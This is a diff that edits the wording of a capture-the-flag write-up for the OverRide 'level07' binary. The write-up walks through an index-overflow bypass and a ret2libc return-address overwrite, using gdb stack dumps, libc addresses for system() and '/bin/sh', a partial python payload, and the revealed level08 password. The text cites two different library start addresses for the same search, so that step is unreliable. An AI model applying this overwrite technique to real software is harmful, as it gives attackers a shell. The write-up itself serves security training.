@@ -1,6 +1,6 @@
 # Program behavior
 
-It seems that programs runs some sort of simple storage service program it can write number to index, read number from index and quit. Those all also three avaliable commands. We can see that some index are reserved to be written in by will but read works on all of them.
+It seems that the program runs some sort of simple storage service. It can write numbers to an index, read numbers from an index, and quit. Those are the three available commands. We can see that some indexes are reserved and cannot be written to, but reading works on all of them.
 
 ```bash
 level07@OverRide:~$ ./level07 
@@ -254,7 +254,7 @@ undefined4 store_number(int param_1)
 
 ## Code Analysis
 
-Let's take a look at storing function especialy intresting lines are:
+Let's take a look at the storing function. The following lines are especially interesting:
 
 ``` c
 if ((uVar2 % 3 == 0) || (uVar1 >> 0x18 == 0xb7)) {
@@ -265,32 +265,36 @@ if ((uVar2 % 3 == 0) || (uVar1 >> 0x18 == 0xb7)) {
   }
 ```
 
-Where are uVar2 is `index` input and uVar1 is `value`. Telling us that we can't at indexes divisible with 3. And that values can't be in form staring with 0xb7*. We assume that value limitations restrict writing certain addresses. 
+Here, `uVar2` is the input `index` and `uVar1` is the input `value`. This tells us that we cannot write to indexes divisible by 3. It also tells us that values cannot start with `0xb7*`. We assume that the value limitation restricts writing certain addresses.
 
-Second intresting line is:
+The second interesting line is:
 
 ``` c
 *(uint *)(uVar2 * 4 + param_1) = uVar1;
 ```
 
-We can see that uVar2 is multiplied by 4. Which means that the highest two bytes get oveflowed.  We can avoid `uVar2 % 3 == 0` check with manuplating higest 2 bits.
+We can see that `uVar2` is multiplied by 4, which means that the highest two bytes can overflow. We can avoid the `uVar2 % 3 == 0` check by manipulating the highest 2 bits.
 
-Secondly we can see that main is calling return on `quit` input so we can possibly over write **return adress** since stpre has no real upper limit for index.
+Secondly, we can see that `main` calls `return` when the `quit` command is entered. This means we can possibly overwrite the **return address**, since `store` has no real upper limit for the index.
 
 # Design payload
 
-First we need to find index to overwrite it:
+First, we need to find the index to overwrite.
 
 ## GDB getting return address
 
 ``` bash
 level07@OverRide:~$ gdb level07 
 ```
-We set a breakpoint right after store function which will help us inspect stack that we wrote into.
+
+We set a breakpoint right after the `store` function, which will help us inspect the stack where we wrote our value.
+
 ``` bash
 b *0x080488ef
 ```
-we run the program and enter recognisable value at index 1.
+
+We run the program and enter a recognizable value at index 1.
+
 ``` bash
 (gdb) start
 Temporary breakpoint 2 at 0x8048729
@@ -317,7 +321,8 @@ Input command: store
 Breakpoint 1, 0x080488ef in main ()
 ```
 
-Then we find return address it is the same one is saved eip in frame
+Then we find the return address. It is the same address as the saved EIP in the frame.
+
 ``` bash
 (gdb) info frame
 Stack level 0, frame at 0xffffd720:
@@ -327,10 +332,12 @@ Stack level 0, frame at 0xffffd720:
  Saved registers:
   ebx at 0xffffd70c, ebp at 0xffffd718, esi at 0xffffd710, edi at 0xffffd714, eip at 0xffffd71c
 ```
-Our return address is `0xf7e45513`.
-Than we search for ur inputed value (128 or 0x00000080) at index 1. And known return address to know at which index it is saves
 
-We scan big chunk of stack.
+Our return address is `0xf7e45513`.
+
+Next, we search for our input value (128 or 0x00000080) at index 1. We also know the return address, so we can find the index at which it is stored.
+
+We scan a large chunk of the stack.
 
 ``` bash
 (gdb)  x/250wx $esp
@@ -363,7 +370,6 @@ We scan big chunk of stack.
 0xffffd6d0:	0x00000000	0x00000000	0x00000000	0x00000000
 0xffffd6e0:	0x00000000	0x00000001	0x726f7473	0x00000065
 0xffffd6f0:	0x00000000	0x00000000	0x00000000	0x3cfacb00
----Type <return> to continue, or q <return> to quit---
 0xffffd700:	0xf7feb620	0x00000000	0x08048a09	0xf7fceff4
 0xffffd710:	0x00000000	0x00000000	0x00000000	0xf7e45513 // Return address from the frame is the last word in this line 
 0xffffd720:	0x00000001	0xffffd7b4	0xffffd7bc	0xf7fd3000 // which maps on index 114
@@ -393,29 +399,27 @@ We scan big chunk of stack.
 0xffffd8a0:	0x0000000f	0xffffd8cb	0x00000000	0x00000000
 0xffffd8b0:	0x00000000	0x00000000	0x78000000	0x123cfacb
 0xffffd8c0:	0xa7d86bcc	0x7c067997	0x698dfde3	0x00363836
----Type <return> to continue, or q <return> to quit---
 0xffffd8d0:	0x00000000	0x00000000	0x00000000	0x00000000
 0xffffd8e0:	0x00000000	0x00000000	0x00000000	0x00000000
 0xffffd8f0:	0x00000000	0x00000000	0x00000000	0x00000000
-0xffffd900:	0x00000000	0x00000000	0x00000000	0x00000000
-0xffffd910:	0x00000000	0x00000000
+0xffffd900:	0x00000000	0x00000000
 ```
 
-The index to over write is `114`. Since it is devidable by 3 so we need to add 0x40000000 to it as discussed in the chapter above which is '1073741824' 
+The index to overwrite is `114`. Since it is divisible by 3, we need to add `0x40000000` to it, as discussed in the chapter above, which gives us `1073741824`.
 
-Secondly we need to find address from where we want te excute and possible parameters.
+Secondly, we need to find the address from which we want to execute code and its possible parameters.
 
 ## Locate the Address of `system()`
 
 The address of the `system()` function inside `libc` must be identified.
 
-With `gdb` we need to run
+With `gdb`, we need to run:
 
 ```bash
 gdb ./level07
 ```
 
-and inside the debugger
+And inside the debugger:
 
 ```bash
  start
@@ -436,15 +440,15 @@ This function will execute shell commands.
 
 A valid pointer to the `"/bin/sh"` string must be supplied as the first argument to `system()`.
 
-To find address of such a string we will do blanket search over all included librarys.
+To find the address of such a string, we will do a blanket search across all included libraries.
 
-To display all included librarys at runtime:
+To display all included libraries at runtime:
 
 ```bash
 gdb ./level07
 ```
 
-and inside the debugger
+And inside the debugger:
 
 ```bash
  start
@@ -452,14 +456,15 @@ and inside the debugger
 ```
 
 This returns something similar to:
+
 ```bash
 process 1644
 Mapped address spaces:
 
 	Start Addr   End Addr       Size     Offset objfile
-	 0x8048000  0x8049000     0x1000        0x0 /home/users/level07/level07
-	 0x8049000  0x804a000     0x1000     0x1000 /home/users/level07/level07
-	 0x804a000  0x804b000     0x1000     0x2000 /home/users/level07/level07
+	 0x8048000 0x8049000     0x1000        0x0 /home/users/level07/level07
+	 0x8049000 0x804a000     0x1000     0x1000 /home/users/level07/level07
+	 0x804a000 0x804b000     0x1000     0x2000 /home/users/level07/level07
 	0xf7e2b000 0xf7e2c000     0x1000        0x0 
 	0xf7e2c000 0xf7fcc000   0x1a0000        0x0 /lib32/libc-2.15.so
 	0xf7fcc000 0xf7fcd000     0x1000   0x1a0000 /lib32/libc-2.15.so
@@ -474,7 +479,7 @@ Mapped address spaces:
 	0xfffdd000 0xffffe000    0x21000        0x0 [stack]
 ```
 
-To scan all libraries globally, start at the lowest library address `(0xb7e2c000)` and define a search range of `2000000 bytes` to ensure full coverage
+To scan all libraries globally, start at the lowest library address `(0xb7e2c000)` and define a search range of `2000000 bytes` to ensure full coverage.
 
 ```bash
   find 0xf7e2b000, +2000000, "/bin/sh"
@@ -486,13 +491,16 @@ Address used:
 0xf7f897ec
 ```
 
-## Sumaray
+## Summary
 
-So we want to write system() address 4159090384 (0xf7e6aed0)  at index 1073741824(114 + 0x40000000)
-For index 115 we don't care about since that a space for return value.
-At index 116 we give system() the first parameter which is "bin/sh" address 4160568180(0xf7f897ec).
+So, we want to write the `system()` address `4159090384 (0xf7e6aed0)` at index `1073741824 (114 + 0x40000000)`.
 
-So we assemble the payload:
+For index 115, we don't care about it since that is a space for the return value.
+
+At index 116, we give `system()` its first parameter, which is the `"/bin/sh"` address `4160568180 (0xf7f897ec)`.
+
+So, we assemble the payload:
+
 ``` bash
 (python -c 'import sys, time
 input_store = "store"
@@ -540,7 +548,6 @@ cat: backups/home/users/level08/.pass: Permission denied
 cat /home/users/level08/.pass       
 7WJ6jFBzrcjEYXudxnM3kdW7n3qyxR6tk2xGrkSC
 ```
-
 
 # Pass
 
